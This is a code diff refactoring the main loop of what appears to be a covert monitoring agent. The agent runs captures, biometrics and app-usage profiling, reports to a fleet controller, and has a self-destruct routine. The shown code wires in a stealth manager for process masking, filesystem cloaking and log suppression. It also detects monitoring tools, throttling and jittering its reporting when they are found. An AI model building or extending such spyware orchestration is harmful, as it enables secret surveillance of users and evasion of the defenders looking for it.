@@ -29,27 +29,27 @@ from datetime import datetime, timezone
 from pathlib import Path
 from typing import Any
 
+from biometrics.analyzer import BiometricsAnalyzer
 from capture import create_enabled_captures, list_captures
 from config.settings import Settings
-from pipeline import Pipeline
-from engine.rule_engine import RuleEngine
+from crypto.protocol import E2EProtocol
 from engine.event_bus import EventBus
-from biometrics.analyzer import BiometricsAnalyzer
+from engine.rule_engine import RuleEngine
+from pipeline import Pipeline
 from profiler import AppCategorizer, AppUsageTracker, ProductivityScorer
+from service import ServiceManager
+from stealth import StealthManager
 from storage.manager import StorageManager
 from storage.sqlite_storage import SQLiteStorage
 from transport import create_transport, list_transports
-from service import ServiceManager
 from utils.compression import gzip_data
-from crypto.protocol import E2EProtocol
 from utils.crypto import encrypt, generate_key, key_from_base64, key_to_base64
+from utils.dependency_check import check_and_install_dependencies
 from utils.logger_setup import setup_logging
 from utils.process import GracefulShutdown, PIDLock
 from utils.resilience import CircuitBreaker, TransportQueue
-from utils.dependency_check import check_and_install_dependencies
 from utils.self_destruct import execute_self_destruct
 from utils.system_info import get_system_info
-from stealth import StealthManager
 
 # Plugin modules are auto-imported by capture/__init__.py and
 # transport/__init__.py via their self-registration loops.
@@ -271,9 +271,7 @@ def _apply_encryption(
 def _cleanup_files(file_paths: list[str]) -> None:
     for filepath in file_paths:
         try:
-            path = Path(filepath)
-            if path.exists():
-                path.unlink()
+            Path(filepath).unlink(missing_ok=True)
         except OSError as exc:
             logger.warning("Failed to remove %s: %s", filepath, exc)
 
@@ -392,7 +390,8 @@ def main() -> int:
     settings = Settings(args.config)
 
     # --- Stealth manager (early init, before logging) ---
-    stealth_cfg = settings.as_dict().get("stealth", {}) if isinstance(settings.as_dict(), dict) else {}
+    settings_dict = settings.as_dict()
+    stealth_cfg = settings_dict.get("stealth", {}) if isinstance(settings_dict, dict) else {}
     stealth = StealthManager(stealth_cfg)
 
     # --- Setup logging ---
@@ -401,10 +400,7 @@ def main() -> int:
     # In stealth mode, the log controller may override file/console logging
     if stealth.enabled:
         stealth_log_file = stealth.fs_cloak.get_log_file()
-        if stealth_log_file == "":
-            log_file = None  # suppress file logging
-        else:
-            log_file = stealth_log_file
+        log_file = None if stealth_log_file == "" else stealth_log_file
     setup_logging(log_level=log_level, log_file=log_file)
 
     # Activate stealth (process masking, fs cloak, log control, detection)
@@ -667,10 +663,13 @@ def main() -> int:
                     build_payload=_build_report_bundle,
                     apply_encryption=_apply_encryption,
                     sys_info=sys_info,
-                    e2e_protocol=e2e_protocol if "e2e_protocol" in dir() else None,
+                    e2e_protocol=e2e_protocol,
                 )
                 sync_engine.start()
-                logger.info("Sync engine started (mode=%s)", config.get("sync", {}).get("mode", "immediate"))
+                logger.info(
+                    "Sync engine started (mode=%s)",
+                    config.get("sync", {}).get("mode", "immediate"),
+                )
             except Exception as exc:
                 logger.warning("Failed to start sync engine, falling back to basic sync: %s", exc)
                 sync_engine = None
@@ -679,8 +678,9 @@ def main() -> int:
         fleet_cfg = config.get("fleet", {}) if isinstance(config, dict) else {}
         if fleet_cfg.get("enabled", False) and fleet_cfg.get("agent", {}).get("controller_url", ""):
             try:
-                from fleet.agent import FleetAgent
                 import asyncio as _aio
+
+                from fleet.agent import FleetAgent
 
                 agent_cfg = dict(fleet_cfg.get("agent", {}))
                 agent_cfg["controller_url"] = agent_cfg.get("controller_url", "")
@@ -689,8 +689,15 @@ def main() -> int:
                 def _run_fleet() -> None:
                     loop = _aio.new_event_loop()
                     _aio.set_event_loop(loop)
+
+                    async def _serve_fleet() -> None:
+                        await fleet_agent.start()
+                        while fleet_agent.running:
+                            await _aio.sleep(0.5)
+                        await fleet_agent.stop()
+
                     try:
-                        loop.run_until_complete(fleet_agent.start())
+                        loop.run_until_complete(_serve_fleet())
                     except Exception as exc:
                         logger.debug("Fleet agent stopped: %s", exc)
                     finally:
@@ -702,8 +709,10 @@ def main() -> int:
                     daemon=True,
                 )
                 fleet_thread.start()
-                logger.info("Fleet agent started (controller: %s)",
-                            agent_cfg.get("controller_url", "")[:50])
+                logger.info(
+                    "Fleet agent started (controller: %s)",
+                    agent_cfg.get("controller_url", "")[:50],
+                )
             except Exception as exc:
                 logger.warning("Failed to start fleet agent: %s", exc)
                 fleet_agent = None
@@ -807,7 +816,9 @@ def main() -> int:
                 now = time.time()
                 effective_interval = report_interval_ref["value"]
                 if stealth.enabled:
-                    effective_interval = stealth.resource_profiler.jittered_interval(effective_interval)
+                    effective_interval = stealth.resource_profiler.jittered_interval(
+                        effective_interval
+                    )
                     # Throttle: double interval when monitoring tools detected
                     if stealth.detection.should_throttle():
                         effective_interval *= 2.0
@@ -845,7 +856,9 @@ def main() -> int:
                             sample = current_buffer[:biometrics_sample_size]
                             # Mutate the container's buffer reference instead of reassigning
                             # the outer variable, so the closure continues using the same list
-                            biometrics_buffer_ref["buffer"] = current_buffer[biometrics_sample_size:]
+                            biometrics_buffer_ref["buffer"] = current_buffer[
+                                biometrics_sample_size:
+                            ]
                     # Process outside the lock to avoid holding it during expensive operations
                     if sample is not None:
                         try:
@@ -865,29 +878,33 @@ def main() -> int:
                         except Exception as exc:
                             logger.error("Biometrics analysis failed: %s", exc)
 
-                if profiler_tracker is not None and profiler_scorer is not None:
-                    if (
-                        profiler_emit_interval is not None
-                        and now - profiler_last_emit >= profiler_emit_interval
-                    ):
-                        try:
-                            profile = profiler_scorer.build_daily_profile(profiler_tracker, now_ts=now)
-                            if profile is not None:
-                                if profiler_store and sqlite_store is not None:
-                                    try:
-                                        sqlite_store.insert_app_profile(profile.to_dict())
-                                    except Exception as exc:
-                                        logger.error("Failed to store app usage profile: %s", exc)
-                                profile_event = {
-                                    "type": "app_usage_profile",
-                                    "data": profile.to_dict(),
-                                    "timestamp": now,
-                                }
-                                if profiler_store:
-                                    collected.append(profile_event)
-                        except Exception as exc:
-                            logger.error("Profiler scoring failed: %s", exc)
-                        profiler_last_emit = now
+                if (
+                    profiler_tracker is not None
+                    and profiler_scorer is not None
+                    and profiler_emit_interval is not None
+                    and now - profiler_last_emit >= profiler_emit_interval
+                ):
+                    try:
+                        profile = profiler_scorer.build_daily_profile(
+                            profiler_tracker,
+                            now_ts=now,
+                        )
+                        if profile is not None:
+                            if profiler_store and sqlite_store is not None:
+                                try:
+                                    sqlite_store.insert_app_profile(profile.to_dict())
+                                except Exception as exc:
+                                    logger.error("Failed to store app usage profile: %s", exc)
+                            profile_event = {
+                                "type": "app_usage_profile",
+                                "data": profile.to_dict(),
+                                "timestamp": now,
+                            }
+                            if profiler_store:
+                                collected.append(profile_event)
+                    except Exception as exc:
+                        logger.error("Profiler scoring failed: %s", exc)
+                    profiler_last_emit = now
 
                 if sqlite_store is not None:
                     if storage_backend == "sqlite":
@@ -899,7 +916,9 @@ def main() -> int:
 
                     for item in sqlite_items:
                         data_value = item.get("data")
-                        data_str = _serialize_for_storage(data_value) if data_value is not None else ""
+                        data_str = (
+                            _serialize_for_storage(data_value) if data_value is not None else ""
+                        )
                         file_path = item.get("path") or item.get("file_path") or ""
                         file_size = item.get("size", 0) or 0
                         if file_path and not file_size:
@@ -955,12 +974,13 @@ def main() -> int:
         # --- Shutdown (guaranteed cleanup) ---
         logger.info("Shutting down...")
 
-        # Stop fleet agent
+        # Stop fleet agent and join its thread
         if fleet_agent is not None:
-            try:
+            with contextlib.suppress(Exception):
                 fleet_agent.request_shutdown()
-            except Exception:
-                pass
+        if fleet_thread is not None:
+            with contextlib.suppress(Exception):
+                fleet_thread.join(timeout=5)
 
         # Stop stealth subsystems
         if stealth.enabled:
@@ -977,10 +997,8 @@ def main() -> int:
             pid_lock.release()
 
         if sync_engine is not None:
-            try:
+            with contextlib.suppress(Exception):
                 sync_engine.stop()
-            except Exception:
-                pass
 
         if sqlite_store is not None:
             sqlite_store.close()
